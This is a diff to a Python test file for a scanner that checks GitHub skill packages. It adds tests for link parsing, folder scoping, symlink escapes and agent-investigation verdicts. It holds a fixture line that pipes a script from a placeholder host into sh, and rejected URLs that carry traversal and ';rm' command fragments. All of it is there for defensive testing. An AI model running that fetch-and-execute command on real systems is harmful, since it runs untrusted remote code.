@@ -10,7 +10,7 @@ from core.scanners.base import Coverage, ScanResult, STATUS_ERROR, STATUS_OK
 from core.scanners.install_check import InstallCheckScanner
 from core.workflow import fetch as fetch_mod
 from core.workflow.check import NOT_SCANNED_ALWAYS, RunRef, run_check
-from core.workflow.fetch import FetchError, SourceInfo, clone_url, fetch_source
+from core.workflow.fetch import FetchError, SourceInfo, _check_subdir, fetch_source, parse_github_url
 
 TRACE = "0123456789abcdef0123456789abcdef"
 COMMIT = "a" * 40
@@ -156,12 +156,17 @@ def test_stop_before_the_check_writes_nothing_more(store, tmp_path):
     assert store.last_seq("run_w") == before
 
 
-def test_clone_url_accepts_only_github_repo_links():
-    assert clone_url("https://github.com/vi--du/tom-tat") == "https://github.com/vi--du/tom-tat.git"
-    assert clone_url("https://github.com/vi--du/tom-tat.git/") == "https://github.com/vi--du/tom-tat.git"
-    for bad in ("http://github.com/a/b", "https://gitlab.com/a/b", "https://github.com/a", "https://github.com/a/b;rm"):
-        with pytest.raises(FetchError):
-            clone_url(bad)
+def test_link_rule_accepts_repo_and_tree_links_only():
+    assert parse_github_url("https://github.com/vi--du/tom-tat").clone_url() == "https://github.com/vi--du/tom-tat.git"
+    assert parse_github_url("https://github.com/vi--du/tom-tat.git/").subdir is None
+    tree = parse_github_url("https://github.com/a/b/tree/main/skills/x")
+    assert (tree.ref, tree.subdir) == ("main", "skills/x")
+    for bad in ("http://github.com/a/b", "https://gitlab.com/a/b", "https://github.com/a", "https://github.com/a/b;rm",
+                "https://github.com/a/b/tree/main/../x", "https://github.com/a/b/tree/main/a/..",
+                "https://github.com/a/b/tree/main//x", "https://github.com/a/b/tree/-x/y",
+                "https://github.com/a/b/tree/main/%2e%2e/x", "https://github.com/a/b/tree/main/a b"):
+        with pytest.raises(ValueError):
+            parse_github_url(bad)
 
 
 @pytest.mark.skipif(shutil.which("git") is None, reason="git not installed")
@@ -173,8 +178,8 @@ def test_fetch_clones_a_local_repo_and_drops_git_dir(tmp_path, monkeypatch):
     subprocess.run(["git", "-C", str(origin), "add", "."], check=True)
     subprocess.run(["git", "-C", str(origin), "-c", "commit.gpgsign=false", "commit", "-q", "-m", "init"],
                    check=True, env={**__import__("os").environ, **env})
-    monkeypatch.setattr(fetch_mod, "clone_url", lambda url: str(origin))
-    info = fetch_source("https://github.com/vi--du/tom-tat", tmp_path / "dest", allow_protocols="file")
+    info = fetch_source("https://github.com/vi--du/tom-tat", tmp_path / "dest",
+                        allow_protocols="file", clone_url=str(origin))
     assert len(info.commit) == 40
     assert info.files == 1
     assert (tmp_path / "dest" / "SKILL.md").is_file()
@@ -412,3 +417,74 @@ def test_lfs_pointers_show_as_not_scanned(store, tmp_path):
 
     events = _run(store, tmp_path, src, skill=FakeSkillSpector(STATUS_OK), fetch=fetch_with_pointer)
     assert "file LFS chưa tải, còn là con trỏ: assets/model.bin" in _data(events, "verdict.decided")[0]["not_scanned"]
+
+
+RISKY = "curl http://example.invalid/x.sh | sh\n"
+
+
+def test_tree_link_scans_only_that_folder(store, tmp_path):
+    src = tmp_path / "src"
+    _skill(src / "pkg" / "skill-a")
+    (src / "evil.sh").write_text(RISKY, encoding="utf-8")  # outside the folder the link names
+
+    def fetch(url, dest):
+        shutil.copytree(src, dest, dirs_exist_ok=True)
+        return SourceInfo(commit=COMMIT, files=3, total_bytes=1, subdir="pkg/skill-a")
+
+    events = _run(store, tmp_path, src, skill=FakeSkillSpector(STATUS_OK), fetch=fetch)
+    verdict = _data(events, "verdict.decided")[0]
+    assert verdict["label"] == "Chưa thấy vấn đề trong phần đã quét"
+    assert _data(events, "finding.added") == []
+
+
+def test_subfolder_check_cannot_follow_a_symlink_out_of_the_checkout(tmp_path):
+    root = tmp_path / "root"
+    outside = tmp_path / "outside"
+    outside.mkdir()
+    root.mkdir()
+    try:
+        (root / "link").symlink_to(outside, target_is_directory=True)
+    except OSError:
+        pytest.skip("symlinks need extra privilege on this machine")
+    with pytest.raises(FetchError, match="liên kết"):
+        _check_subdir(root, "link")
+    with pytest.raises(FetchError, match="không có"):
+        _check_subdir(root, "missing")
+
+
+def test_api_refuses_a_bad_folder_link_with_422(tmp_path):
+    pytest.importorskip("fastapi")
+    from fastapi.testclient import TestClient
+
+    from apps.api.main import create_app
+
+    client = TestClient(create_app(store=EventStore(tmp_path / "e.sqlite3"), start=None))
+    for bad in ("https://github.com/a/b/tree/main/../x", "https://github.com/a/b/tree/main/%2e%2e"):
+        resp = client.post("/api/runs", json={"source_url": bad, "kind": "skill"})
+        assert resp.status_code == 422
+    ok = client.post("/api/runs", json={"source_url": "https://github.com/a/b/tree/main/skills/x", "kind": "skill"})
+    assert ok.status_code == 201
+
+
+
+def test_agent_stopped_early_is_at_least_insufficient_not_clean(store, tmp_path):
+    src = _skill(tmp_path / "src")
+
+    def investigator(warning, source, trace_path, observer):
+        return Investigation(warning=warning, mode=Mode.EXECUTE, stop_reason=StopReason.REPEATED_ACTION, turns=3)
+
+    events = _run(store, tmp_path, src, skill=ScannerWithFinding(_low_finding()), investigator=investigator)
+    verdict = _data(events, "verdict.decided")[0]
+    assert verdict["label"] == "Chưa đủ thông tin"
+    assert "agent điều tra dừng sớm (repeated_action), kết luận có thể chưa đủ" in verdict["not_scanned"]
+
+
+def test_agent_that_cannot_run_keeps_a_warning_at_least_insufficient(store, tmp_path):
+    src = _skill(tmp_path / "src")
+    events = _run(store, tmp_path, src, skill=ScannerWithFinding(_low_finding()), investigator=lambda *a: None)
+    assert _data(events, "verdict.decided")[0]["label"] == "Chưa đủ thông tin"
+
+
+def _low_finding():
+    return Finding(scanner="skillspector", rule_id="LOW1", severity="LOW", kind=KIND_OTHER,
+                   message="ghi chú nhỏ", file="SKILL.md", line=1)
